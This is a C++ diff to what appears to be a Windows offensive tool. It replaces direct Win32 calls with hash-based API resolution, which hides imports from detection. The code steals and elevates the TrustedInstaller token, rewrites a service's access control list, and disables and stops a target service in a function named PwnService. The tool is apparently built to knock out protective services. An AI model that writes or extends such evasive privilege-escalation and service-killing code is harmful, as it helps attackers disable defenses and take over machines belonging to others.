@@ -5,55 +5,99 @@
 #include <winsvc.h>
 #include <aclapi.h>
 
+#include "api_resolver.h"
+
 namespace {
 
 DWORD GetPidByName(const std::wstring& processName) {
+    const auto createToolhelp32Snapshot =
+        rpc::api::Resolve<decltype(&CreateToolhelp32Snapshot)>(
+            rpc::api::H_CreateToolhelp32Snapshot);
+    const auto process32FirstW =
+        rpc::api::Resolve<decltype(&Process32FirstW)>(
+            rpc::api::H_Process32FirstW);
+    const auto process32NextW =
+        rpc::api::Resolve<decltype(&Process32NextW)>(
+            rpc::api::H_Process32NextW);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
+    if (createToolhelp32Snapshot == nullptr ||
+        process32FirstW == nullptr ||
+        process32NextW == nullptr ||
+        closeHandle == nullptr) {
+        return 0;
+    }
+
     PROCESSENTRY32W pe32;
     pe32.dwSize = sizeof(PROCESSENTRY32W);
-    HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    HANDLE hSnapshot = createToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
     if (hSnapshot == INVALID_HANDLE_VALUE) return 0;
     DWORD pid = 0;
-    if (Process32FirstW(hSnapshot, &pe32)) {
+    if (process32FirstW(hSnapshot, &pe32)) {
         do {
             if (processName == pe32.szExeFile) {
                 pid = pe32.th32ProcessID;
                 break;
             }
-        } while (Process32NextW(hSnapshot, &pe32));
+        } while (process32NextW(hSnapshot, &pe32));
     }
-    CloseHandle(hSnapshot);
+    closeHandle(hSnapshot);
     return pid;
 }
 
 bool StartTrustedInstallerService() {
-    SC_HANDLE hSCManager = OpenSCManagerW(NULL, NULL, SC_MANAGER_CONNECT);
+    const auto openSCManagerW =
+        rpc::api::Resolve<decltype(&OpenSCManagerW)>(
+            rpc::api::H_OpenSCManagerW);
+    const auto openServiceW =
+        rpc::api::Resolve<decltype(&OpenServiceW)>(rpc::api::H_OpenServiceW);
+    const auto queryServiceStatusEx =
+        rpc::api::Resolve<decltype(&QueryServiceStatusEx)>(
+            rpc::api::H_QueryServiceStatusEx);
+    const auto startServiceW =
+        rpc::api::Resolve<decltype(&StartServiceW)>(rpc::api::H_StartServiceW);
+    const auto closeServiceHandle =
+        rpc::api::Resolve<decltype(&CloseServiceHandle)>(
+            rpc::api::H_CloseServiceHandle);
+    const auto sleep =
+        rpc::api::Resolve<decltype(&Sleep)>(rpc::api::H_Sleep);
+    if (openSCManagerW == nullptr ||
+        openServiceW == nullptr ||
+        queryServiceStatusEx == nullptr ||
+        startServiceW == nullptr ||
+        closeServiceHandle == nullptr ||
+        sleep == nullptr) {
+        return false;
+    }
+
+    SC_HANDLE hSCManager = openSCManagerW(NULL, NULL, SC_MANAGER_CONNECT);
     if (!hSCManager) return false;
 
-    SC_HANDLE hService = OpenServiceW(
+    SC_HANDLE hService = openServiceW(
         hSCManager,
         L"TrustedInstaller",
         SERVICE_START | SERVICE_QUERY_STATUS);
     if (!hService) {
-        CloseServiceHandle(hSCManager);
+        closeServiceHandle(hSCManager);
         return false;
     }
 
     SERVICE_STATUS_PROCESS ssp;
     DWORD bytesNeeded;
-    if (QueryServiceStatusEx(
+    if (queryServiceStatusEx(
         hService,
         SC_STATUS_PROCESS_INFO,
         (LPBYTE)&ssp,
         sizeof(SERVICE_STATUS_PROCESS),
         &bytesNeeded)) {
         if (ssp.dwCurrentState != SERVICE_RUNNING) {
-            StartService(hService, 0, NULL);
-            Sleep(2000);
+            startServiceW(hService, 0, NULL);
+            sleep(2000);
         }
     }
 
-    CloseServiceHandle(hService);
-    CloseServiceHandle(hSCManager);
+    closeServiceHandle(hService);
+    closeServiceHandle(hSCManager);
     return true;
 }
 
@@ -69,15 +113,32 @@ HANDLE GetTrustedInstallerToken() {
         return NULL;
     }
 
-    HANDLE hProcess = OpenProcess(PROCESS_QUERY_INFORMATION, FALSE, pid);
+    const auto openProcess =
+        rpc::api::Resolve<decltype(&OpenProcess)>(rpc::api::H_OpenProcess);
+    const auto openProcessToken =
+        rpc::api::Resolve<decltype(&OpenProcessToken)>(
+            rpc::api::H_OpenProcessToken);
+    const auto duplicateTokenEx =
+        rpc::api::Resolve<decltype(&DuplicateTokenEx)>(
+            rpc::api::H_DuplicateTokenEx);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
+    if (openProcess == nullptr ||
+        openProcessToken == nullptr ||
+        duplicateTokenEx == nullptr ||
+        closeHandle == nullptr) {
+        return NULL;
+    }
+
+    HANDLE hProcess = openProcess(PROCESS_QUERY_INFORMATION, FALSE, pid);
     if (!hProcess) return NULL;
 
     HANDLE hToken = NULL;
-    OpenProcessToken(hProcess, TOKEN_DUPLICATE | TOKEN_QUERY, &hToken);
+    openProcessToken(hProcess, TOKEN_DUPLICATE | TOKEN_QUERY, &hToken);
 
     HANDLE hNewToken = NULL;
     if (hToken) {
-        DuplicateTokenEx(
+        duplicateTokenEx(
             hToken,
             MAXIMUM_ALLOWED,
             NULL,
@@ -88,10 +149,10 @@ HANDLE GetTrustedInstallerToken() {
         if (hNewToken) {
             EnableAllPrivilegesForToken(hNewToken);
         }
-        CloseHandle(hToken);
+        closeHandle(hToken);
     }
 
-    CloseHandle(hProcess);
+    closeHandle(hProcess);
     return hNewToken;
 }
 
@@ -107,17 +168,53 @@ bool GrantSystemFullAccess(const std::wstring& serviceName) {
     EXPLICIT_ACCESS ea = { 0 };
     DWORD dwRes = 0;
 
-    hSCManager = OpenSCManager(NULL, NULL, SC_MANAGER_CONNECT);
+    const auto openSCManagerW =
+        rpc::api::Resolve<decltype(&OpenSCManagerW)>(
+            rpc::api::H_OpenSCManagerW);
+    const auto openServiceW =
+        rpc::api::Resolve<decltype(&OpenServiceW)>(rpc::api::H_OpenServiceW);
+    const auto getSecurityInfo =
+        rpc::api::Resolve<decltype(&GetSecurityInfo)>(
+            rpc::api::H_GetSecurityInfo);
+    const auto allocateAndInitializeSid =
+        rpc::api::Resolve<decltype(&AllocateAndInitializeSid)>(
+            rpc::api::H_AllocateAndInitializeSid);
+    const auto setEntriesInAclW =
+        rpc::api::Resolve<decltype(&SetEntriesInAclW)>(
+            rpc::api::H_SetEntriesInAclW);
+    const auto setSecurityInfo =
+        rpc::api::Resolve<decltype(&SetSecurityInfo)>(
+            rpc::api::H_SetSecurityInfo);
+    const auto freeSid =
+        rpc::api::Resolve<decltype(&FreeSid)>(rpc::api::H_FreeSid);
+    const auto localFree =
+        rpc::api::Resolve<decltype(&LocalFree)>(rpc::api::H_LocalFree);
+    const auto closeServiceHandle =
+        rpc::api::Resolve<decltype(&CloseServiceHandle)>(
+            rpc::api::H_CloseServiceHandle);
+    if (openSCManagerW == nullptr ||
+        openServiceW == nullptr ||
+        getSecurityInfo == nullptr ||
+        allocateAndInitializeSid == nullptr ||
+        setEntriesInAclW == nullptr ||
+        setSecurityInfo == nullptr ||
+        freeSid == nullptr ||
+        localFree == nullptr ||
+        closeServiceHandle == nullptr) {
+        return false;
+    }
+
+    hSCManager = openSCManagerW(NULL, NULL, SC_MANAGER_CONNECT);
     if (!hSCManager) {
         return false;
     }
 
-    hService = OpenServiceW(hSCManager, serviceName.c_str(), READ_CONTROL | WRITE_DAC);
+    hService = openServiceW(hSCManager, serviceName.c_str(), READ_CONTROL | WRITE_DAC);
     if (!hService) {
         goto CleanupAccess;
     }
 
-    if (GetSecurityInfo(
+    if (getSecurityInfo(
         hService,
         SE_SERVICE,
         DACL_SECURITY_INFORMATION,
@@ -129,7 +226,7 @@ bool GrantSystemFullAccess(const std::wstring& serviceName) {
         goto CleanupAccess;
     }
 
-    if (!AllocateAndInitializeSid(
+    if (!allocateAndInitializeSid(
         &SIDAuthNT,
         1,
         SECURITY_LOCAL_SYSTEM_RID,
@@ -145,12 +242,12 @@ bool GrantSystemFullAccess(const std::wstring& serviceName) {
     ea.Trustee.TrusteeType = TRUSTEE_IS_USER;
     ea.Trustee.ptstrName = (LPTSTR)pSidSystem;
 
-    dwRes = SetEntriesInAcl(1, &ea, pOldDACL, &pNewDACL);
+    dwRes = setEntriesInAclW(1, &ea, pOldDACL, &pNewDACL);
     if (dwRes != ERROR_SUCCESS) {
         goto CleanupAccess;
     }
 
-    if (SetSecurityInfo(
+    if (setSecurityInfo(
         hService,
         SE_SERVICE,
         DACL_SECURITY_INFORMATION,
@@ -164,22 +261,44 @@ bool GrantSystemFullAccess(const std::wstring& serviceName) {
     result = true;
 
 CleanupAccess:
-    if (pSidSystem) FreeSid(pSidSystem);
-    if (pSD) LocalFree(pSD);
-    if (pNewDACL) LocalFree(pNewDACL);
-    if (hService) CloseServiceHandle(hService);
-    if (hSCManager) CloseServiceHandle(hSCManager);
+    if (pSidSystem) freeSid(pSidSystem);
+    if (pSD) localFree(pSD);
+    if (pNewDACL) localFree(pNewDACL);
+    if (hService) closeServiceHandle(hService);
+    if (hSCManager) closeServiceHandle(hSCManager);
     return result;
 }
 
 void PwnService(const std::wstring& serviceName) {
-    SC_HANDLE hSCManager = OpenSCManager(NULL, NULL, SC_MANAGER_ALL_ACCESS);
+    const auto openSCManagerW =
+        rpc::api::Resolve<decltype(&OpenSCManagerW)>(
+            rpc::api::H_OpenSCManagerW);
+    const auto openServiceW =
+        rpc::api::Resolve<decltype(&OpenServiceW)>(rpc::api::H_OpenServiceW);
+    const auto changeServiceConfigW =
+        rpc::api::Resolve<decltype(&ChangeServiceConfigW)>(
+            rpc::api::H_ChangeServiceConfigW);
+    const auto controlService =
+        rpc::api::Resolve<decltype(&ControlService)>(
+            rpc::api::H_ControlService);
+    const auto closeServiceHandle =
+        rpc::api::Resolve<decltype(&CloseServiceHandle)>(
+            rpc::api::H_CloseServiceHandle);
+    if (openSCManagerW == nullptr ||
+        openServiceW == nullptr ||
+        changeServiceConfigW == nullptr ||
+        controlService == nullptr ||
+        closeServiceHandle == nullptr) {
+        return;
+    }
+
+    SC_HANDLE hSCManager = openSCManagerW(NULL, NULL, SC_MANAGER_ALL_ACCESS);
     if (!hSCManager) return;
 
-    SC_HANDLE hService = OpenServiceW(hSCManager, serviceName.c_str(), SERVICE_ALL_ACCESS);
+    SC_HANDLE hService = openServiceW(hSCManager, serviceName.c_str(), SERVICE_ALL_ACCESS);
 
     if (hService) {
-        ChangeServiceConfig(
+        changeServiceConfigW(
             hService,
             SERVICE_NO_CHANGE,
             SERVICE_DISABLED,
@@ -187,8 +306,8 @@ void PwnService(const std::wstring& serviceName) {
             NULL, NULL, NULL, NULL, NULL, NULL, NULL);
 
         SERVICE_STATUS status;
-        ControlService(hService, SERVICE_CONTROL_STOP, &status);
-        CloseServiceHandle(hService);
+        controlService(hService, SERVICE_CONTROL_STOP, &status);
+        closeServiceHandle(hService);
     }
-    CloseServiceHandle(hSCManager);
+    closeServiceHandle(hSCManager);
 }
